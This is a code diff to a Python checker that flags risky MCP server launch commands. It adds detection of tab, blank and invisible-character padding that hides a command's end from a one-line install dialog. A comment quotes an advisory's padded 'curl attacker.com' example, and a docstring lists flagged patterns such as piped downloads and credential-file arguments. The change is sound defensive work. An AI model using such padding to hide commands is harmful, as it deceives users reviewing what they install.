@@ -18,8 +18,11 @@
                        -EncodedCommand, node -e, python -c), shell operators in arguments, sudo,
                        a download piped to a runner, a package from a git repository, a container
                        with host privileges, the host's root or its container engine's socket
-                       mounted, or without an image digest, and arguments
-                       that name credential files, a whole drive or the whole home folder
+                       mounted, or without an image digest, arguments
+                       that name credential files, a whole drive or the whole home folder,
+                       and a program or argument padded to hide its end from a one-line
+                       view (tabs, line breaks, long runs of blanks, invisible or bidi
+                       characters), quoted with its start and its end
     sandbox_off        the options of a launch that switch a browser's or a runtime's own
                        protection off (--no-sandbox, --disable-web-security, --unsafe-perm)
     skipped_questions  the members of a server entry that let its tool calls run without the
@@ -70,7 +73,7 @@ from . import advisories, commands, home
 from .advisories import NPM, PYPI
 from .leaks import redact
 from .templates import CREDENTIAL_PATTERN, THIS_MACHINE_NAMES
-from .textutil import printable
+from .textutil import printable, printable_ends
 
 # How many words of one command are looked at, how many options after an interpreter (no real one has more),
 # how many characters of its text the patterns read, and how many risks are reported for it.
@@ -127,8 +130,79 @@ def without_address_credentials(text: str) -> str:
 
 
 def _quoted(text: str, limit: int) -> str:
-    """A piece of a command to quote in a message: its secrets masked, printable, at most `limit` characters."""
-    return printable(masked(text[:MAX_QUOTED_CHARS]), limit=limit)
+    """A piece of a command to quote in a message: its secrets masked, printable, at most `limit` characters.
+
+    A piece that hides part of itself from a one-line view (_hides_text) is
+    quoted with its start and its end (printable_ends), and each long run of
+    one blank character as its count ("[300 tabs]"), so that what padding
+    pushes to the end stays in sight. Of such a piece MAX_LINTED_CHARS are read.
+    """
+    if not _hides_text(text[:MAX_LINTED_CHARS]):
+        return printable(masked(text[:MAX_QUOTED_CHARS]), limit=limit)
+    counted = _SAME_BLANK_RUN.sub(_counted_run, text[:MAX_LINTED_CHARS])
+    return printable_ends(masked(counted), limit=limit)
+
+
+# ---- what hides part of a command from a one-line view ----------------------------------------
+#
+# A view that shows a command on one line, cut to its width, shows only the start of an argument padded with tabs:
+# Cursor's MCP install dialog did ("Cursor through 3.9.8 ... allows attackers to conceal malicious commands by
+# padding arguments with tab characters", CVE-2026-149027, github.com/advisories/GHSA-5h8f-3v3w-h2qq, read
+# 2026-12-10; adversa.ai's "DeepJack" write-up gives the example "calc \t\t\t...\t & /c start curl attacker.com").
+# Line breaks, long runs of blanks and characters that do not show as themselves (invisible, bidi, control: what
+# textutil.printable writes as escapes) do the same. A real launch command needs none of them.
+MIN_BLANKS_IN_A_ROW = 16  # a run of blanks this long is padding; a path or a title has one or a few
+_BLANKS_IN_A_ROW = " " * MIN_BLANKS_IN_A_ROW
+_LINE_BREAKS = "\n\r\v\f\x1c\x1d\x1e\x85\u2028\u2029"  # where str.splitlines breaks a line
+_BLANK_RUN = re.compile(r"[^\S\t%s]{%d,}" % (_LINE_BREAKS, MIN_BLANKS_IN_A_ROW))
+_SAME_BLANK_RUN = re.compile(r"(\s)\1{%d,}" % (MIN_BLANKS_IN_A_ROW - 1))  # quoted as its count
+_RUN_NAMES = {"\t": "tabs", "\n": "line breaks", "\r": "line breaks"}  # any other blank: "blanks"
+
+
+def _hides_text(text: str) -> bool:
+    """Whether a piece of a command holds what a one-line view hides: a tab, a line break, MIN_BLANKS_IN_A_ROW
+    blanks in a row, or a character that printable() writes as an escape (invisible, bidi, control)."""
+    if _BLANKS_IN_A_ROW in text or not text.isprintable():  # tabs, line breaks, format and control characters
+        return True
+    # What str.isprintable() accepts and printable() still escapes (the grapheme joiner, fillers, variation
+    # selectors) is found among the text's distinct characters, one at a time; ASCII has none of it.
+    return not text.isascii() and any(printable(ch, limit=1) != ch for ch in set(text))
+
+
+def _counted_run(found: re.Match) -> str:
+    return f" [{len(found.group())} {_RUN_NAMES.get(found.group(1), 'blanks')}] "
+
+
+def _what_hides(text: str) -> str:
+    """What a piece of a command that _hides_text holds, in words: "200 tabs", "a tab and 20 blanks in a row"."""
+    said = []
+    for count, one, many in ((text.count("\t"), "a tab", "tabs"),
+                             (sum(text.count(ch) for ch in _LINE_BREAKS), "a line break", "line breaks")):
+        if count:
+            said.append(one if count == 1 else f"{count} {many}")
+    longest = max((len(run.group()) for run in _BLANK_RUN.finditer(text)), default=0)
+    if longest:
+        said.append(f"{longest} blanks in a row")
+    rest = _BLANK_RUN.sub("", text.translate({ord(ch): None for ch in "\t" + _LINE_BREAKS}))
+    if _hides_text(rest):
+        said.append("characters that do not show as themselves (invisible, bidi, control or unusual blank "
+                    "characters)")
+    return ", ".join(said[:-1]) + " and " + said[-1] if len(said) > 1 else said[0]
+
+
+def _padded(words: list[str]) -> list[str]:
+    """The first word of a launch that hides part of itself from a one-line view (_hides_text), quoted start and
+    end; the others are counted."""
+    hiding = [index for index, word in enumerate(words) if _hides_text(word)]
+    if not hiding:
+        return []
+    first = words[hiding[0]]
+    where = "its program" if hiding[0] == 0 else "an argument"
+    others = len(hiding) - 1
+    more = "" if not others else f" and {others} more argument{'s' if others > 1 else ''} like it"
+    return [f"has {_what_hides(first)} in {where} ({_quoted(first, 120)}){more}, which pushes what follows out of a "
+            "one-line view of the command, such as a client's install dialog, or hides it (Cursor's "
+            "CVE-2026-149027): read it whole"]
 
 
 # While launch_risks reads a command, a bound that ends some reading before the command's end notes it here.
@@ -1411,6 +1485,7 @@ def launch_risks(words: list[str], user_home: str | None = None) -> list[str]:
         risks: list[str] = []
         risks += _inline_code(words)
         risks += _shell_operators(words[1:])
+        risks += _padded(read)
         risks += _elevation(read)
         if _piped_download(" ".join(read)):
             risks.append("downloads something and runs it (a download piped to a shell or interpreter)")
